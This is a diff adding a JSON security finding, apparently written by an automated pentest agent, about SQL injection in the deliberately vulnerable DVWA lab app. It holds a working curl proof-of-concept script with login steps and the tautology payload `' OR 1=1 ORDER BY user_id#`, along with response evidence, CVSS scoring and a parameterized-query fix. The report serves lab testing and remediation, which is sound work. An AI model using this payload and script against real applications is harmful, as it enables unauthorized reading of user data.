@@ -1,0 +1,38 @@
+[
+  {
+    "id": "vuln-0001",
+    "title": "SQL Injection in DVWA /vulnerabilities/sqli/ id parameter",
+    "severity": "high",
+    "timestamp": "2026-12-11 09:06:16 UTC",
+    "description": "The `id` parameter of `GET /vulnerabilities/sqli/` is concatenated unsanitized into a SQL query (DVWA security level Low), allowing an authenticated user to manipulate query predicates and dump every record from the `users` table.",
+    "impact": "An authenticated lab user reads all rows of the `users` table (user_id, first_name, last_name) in a single request — five records dumped (admin, Gordon Brown, Hack Me, Pablo Picasso, Bob Smith). The same injection channel permits UNION-based extraction of credentials (`user`, `password` columns) and any other table in the database. Demonstrated impact is unauthorized read access to the entire users table; write/availability impact was not tested and is not claimed.",
+    "target": "http://host.docker.internal:4280",
+    "technical_analysis": "At DVWA security level Low, the SQL Injection module builds its query by direct string concatenation of the user-supplied `id` parameter (the classic vulnerable pattern `$query = \"SELECT first_name, last_name FROM users WHERE user_id = '$id';\"`). No escaping, type-casting, or parameter binding is applied. Submitting `id=' OR 1=1 ORDER BY user_id#` closes the string literal, injects an always-true OR predicate (collapsing the WHERE clause), re-orders results, and comments out the trailing quote. The server executes the modified query and renders every row of the `users` table. The injected fragment itself is rendered in the ID output field, confirming the first selected column is the attacker-controlled literal.",
+    "poc_description": "1. Log in to DVWA: GET /login.php to obtain the CSRF `user_token`, then POST /login.php with username=admin, password=password, Login=Login, user_token=&lt;token&gt;. 2. Set security level to Low via POST /security.php (security=low, seclev_submit=Submit, user_token=&lt;fresh token&gt;). 3. Send a benign baseline: GET /vulnerabilities/sqli/?id=1&Submit=Submit with the PHPSESSID and security=low cookies — the page returns exactly one record (admin). 4. Send the exploit: GET /vulnerabilities/sqli/?id=' OR 1=1 ORDER BY user_id#&Submit=Submit — the page returns every record from the users table.",
+    "poc_script_code": "```bash\n# 1. Authenticate (CSRF token + session)\ncurl -s -c cookies.txt http://host.docker.internal:4280/login.php -o login_page.html\nTOKEN=$(grep -oP \"user_token' value='\\K[a-f0-9]+\" login_page.html)\ncurl -s -i -b cookies.txt -c cookies.txt -X POST http://host.docker.internal:4280/login.php \\\n  --data-urlencode \"username=admin\" --data-urlencode \"password=password\" \\\n  --data-urlencode \"Login=Login\" --data-urlencode \"user_token=$TOKEN\"\n\n# 2. Set security level to Low\ncurl -s -b cookies.txt -c cookies.txt http://host.docker.internal:4280/security.php -o sec_page.html\nTOKEN=$(grep -oP \"user_token' value='\\K[a-f0-9]+\" sec_page.html)\ncurl -s -b cookies.txt -c cookies.txt -X POST http://host.docker.internal:4280/security.php \\\n  --data-urlencode \"security=low\" --data-urlencode \"seclev_submit=Submit\" \\\n  --data-urlencode \"user_token=$TOKEN\"\n\nSESS=$(grep PHPSESSID cookies.txt | awk '{print $NF}')\nCOOK=\"PHPSESSID=$SESS; security=low\"\n\n# 3. Baseline (benign — single record)\ncurl -s -b \"$COOK\" \"http://host.docker.internal:4280/vulnerabilities/sqli/?id=1&Submit=Submit\"\n\n# 4. Exploit (OR-tautology — dumps all users-table rows)\ncurl -s -b \"$COOK\" --get \"http://host.docker.internal:4280/vulnerabilities/sqli/\" \\\n  --data-urlencode \"id=' OR 1=1 ORDER BY user_id#\" \\\n  --data-urlencode \"Submit=Submit\"\n```",
+    "remediation_steps": "Use parameterized queries (prepared statements) so the `id` value is bound as data, never concatenated into SQL text. Validate that `id` is an integer before use. Apply the DVWA \"Impossible\" security level implementation of this module as the reference fix. These are lab-specific; in any real PHP application, replace string concatenation with PDO/mysqli prepared statements.",
+    "evidence": "Baseline request `GET /vulnerabilities/sqli/?id=1&Submit=Submit` (benign) returned exactly one record:\n\n```html\n<pre>ID: 1<br />First name: admin<br />Surname: admin</pre>\n```\n\nExploit request with `id=' OR 1=1 ORDER BY user_id#` returned all five records from the `users` table in the raw HTTP response body:\n\n```html\n<pre>ID: ' OR 1=1 ORDER BY user_id#<br />First name: admin<br />Surname: admin</pre>\n<pre>ID: ' OR 1=1 ORDER BY user_id#<br />First name: Gordon<br />Surname: Brown</pre>\n<pre>ID: ' OR 1=1 ORDER BY user_id#<br />First name: Hack<br />Surname: Me</pre>\n<pre>ID: ' OR 1=1 ORDER BY user_id#<br />First name: Pablo<br />Surname: Picasso</pre>\n<pre>ID: ' OR 1=1 ORDER BY user_id#<br />First name: Bob<br />Surname: Smith</pre>\n```\n\nThe injected fragment is echoed in the `ID` field (it replaces the queried first column) while the remaining columns show `first_name`/`last_name` values for every user in the table — the OR-tautology collapsed the WHERE clause, proving arbitrary SQL predicate control. Server: nginx/1.30.6, PHP 8.5.11.",
+    "assumptions": "Assumes an authenticated DVWA session (default lab credentials admin/password) with the security level set to Low, which is the pre-configured state of this lab.",
+    "counterevidence": "Argued against the finding: checked whether authentication blocks the vector (it does not — any authenticated lab user can trigger it; unauthenticated requests redirect to login, which is why PR:L); checked whether security level sanitization mitigates it (at Low there is no sanitization — the payload was reflected verbatim into the query and executed); checked whether the response was a false positive (the baseline request id=1 returned exactly one record while the injected payload returned five distinct user records, a differential impossible without SQL predicate manipulation). No parameterized query, input validation, WAF, or error suppression was observed on this path. The only genuine constraint is the lab context: data is fictional training data, and the app is intentionally vulnerable.",
+    "confidence": "high",
+    "confidence_rationale": "Working PoC executed against the live target: the tautology payload returned all five user records from the users table in a single HTTP response, verified against a benign baseline request that returned exactly one record.",
+    "severity_change_conditions": "A working UNION-based extraction of the `user` and `password` columns (credential hashes) would raise integrity/confidentiality impact and push severity toward critical; confirmation that the endpoint is reachable unauthenticated would remove the PR:L constraint.",
+    "fix_effort": "low",
+    "cvss": 7.1,
+    "cvss_breakdown": {
+      "attack_vector": "N",
+      "attack_complexity": "L",
+      "privileges_required": "L",
+      "user_interaction": "N",
+      "scope": "U",
+      "confidentiality": "H",
+      "integrity": "L",
+      "availability": "N"
+    },
+    "method": "GET",
+    "cwe": "CWE-89",
+    "finding_class": "dynamic",
+    "agent_id": "e7a613a0",
+    "agent_name": "SQLi Exploit & Report Agent"
+  }
+]
